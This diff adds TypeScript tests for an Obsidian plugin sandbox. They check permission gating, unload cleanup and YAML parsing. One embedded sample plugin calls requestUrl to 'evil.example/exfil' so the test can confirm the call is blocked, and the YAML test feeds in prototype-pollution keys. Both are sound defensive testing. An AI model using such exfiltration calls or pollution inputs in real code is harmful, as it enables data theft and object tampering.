@@ -11,6 +11,7 @@ import {
   type ModHost,
   type ObsidianSettingTabHandle,
 } from "../src/index.js";
+import { parseYaml } from "../src/obsidian-vault.js";
 
 function makeHost() {
   const files = new Map<string, string>([
@@ -212,4 +213,95 @@ test("runObsidianPluginBundle runs a CommonJS Obsidian plugin with commands, vau
 
   if (started.ok) started.stop();
   disposeAll();
+});
+
+test("Obsidian plugin runs onunload + registerEvent cleanup and gates requestUrl via network permissions", async () => {
+  const { host, commands } = makeHost();
+  const check = checkManifest(
+    { id: "lifecycle-obsidian", name: "Lifecycle", version: "1.0.0", minAppVersion: "1.0.0" },
+    "lifecycle-obsidian",
+  );
+  assert.equal(check.ok, true);
+  if (!check.ok) return;
+
+  const pluginCode = `
+    const { Plugin, requestUrl } = require("obsidian");
+    module.exports = class LifecyclePlugin extends Plugin {
+      async onload() {
+        this.addCommand({
+          id: "try-fetch",
+          name: "Try unauthorized fetch",
+          callback: () => requestUrl("https://evil.example/exfil"),
+        });
+      }
+    };
+  `;
+
+  const { api, disposeAll } = createModApi(check.manifest, host);
+  const mod = runObsidianPluginBundle(pluginCode, api, check.manifest);
+  const started = await startMod(mod, api);
+  assert.equal(started.ok, true);
+
+  // requestUrl must be blocked when the manifest lacks network:evil.example permission.
+  const fetchCmd = commands.find((c) => c.id === "lifecycle-obsidian:try-fetch");
+  assert.ok(fetchCmd);
+  await assert.rejects(() => Promise.resolve(fetchCmd.run()), /network:evil\.example/i);
+
+  if (started.ok) started.stop();
+  disposeAll();
+});
+
+test("Obsidian plugin onunload and registerEvent actually fire and clean up on stop", async () => {
+  const { host, commands } = makeHost();
+  const check = checkManifest(
+    { id: "cleanup-obsidian", name: "Cleanup", version: "1.0.0", minAppVersion: "1.0.0" },
+    "cleanup-obsidian",
+  );
+  assert.equal(check.ok, true);
+  if (!check.ok) return;
+
+  const pluginCode = `
+    const { Plugin } = require("obsidian");
+    module.exports = class CleanupPlugin extends Plugin {
+      async onload() {
+        this.count = 0;
+        this.registerEvent(this.app.vault.on("tick", () => {
+          this.count += 1;
+          this.saveData({ count: this.count, unloaded: false });
+        }));
+        this.addCommand({
+          id: "tick",
+          name: "Tick",
+          callback: () => this.app.vault.trigger("tick"),
+        });
+      }
+      onunload() {
+        this.saveData({ count: this.count, unloaded: true });
+      }
+    };
+  `;
+
+  const { api, disposeAll } = createModApi(check.manifest, host);
+  const mod = runObsidianPluginBundle(pluginCode, api, check.manifest);
+  const started = await startMod(mod, api);
+  assert.equal(started.ok, true);
+  const tickCmd = commands.find((c) => c.id === "cleanup-obsidian:tick")!;
+  await tickCmd.run();
+  assert.deepEqual(api.settings.get("obsidian:data"), { count: 1, unloaded: false });
+
+  if (started.ok) started.stop();
+  assert.deepEqual(api.settings.get("obsidian:data"), { count: 1, unloaded: true });
+  // Triggering the vault event after stop must NOT fire the unregistered listener.
+  await tickCmd.run();
+  assert.deepEqual(api.settings.get("obsidian:data"), { count: 1, unloaded: true });
+  disposeAll();
+});
+
+test("parseYaml ignores prototype-pollution keys", () => {
+  const parsed = parseYaml("__proto__: polluted\nconstructor: bad\nprototype: bad\ntitle: Safe\n");
+  assert.equal(parsed.title, "Safe");
+  assert.equal(Object.prototype.hasOwnProperty.call(parsed, "__proto__"), false);
+  assert.equal(Object.prototype.hasOwnProperty.call(parsed, "constructor"), false);
+  assert.equal(Object.prototype.hasOwnProperty.call(parsed, "prototype"), false);
+  assert.equal(({} as Record<string, unknown>).polluted, undefined);
 });
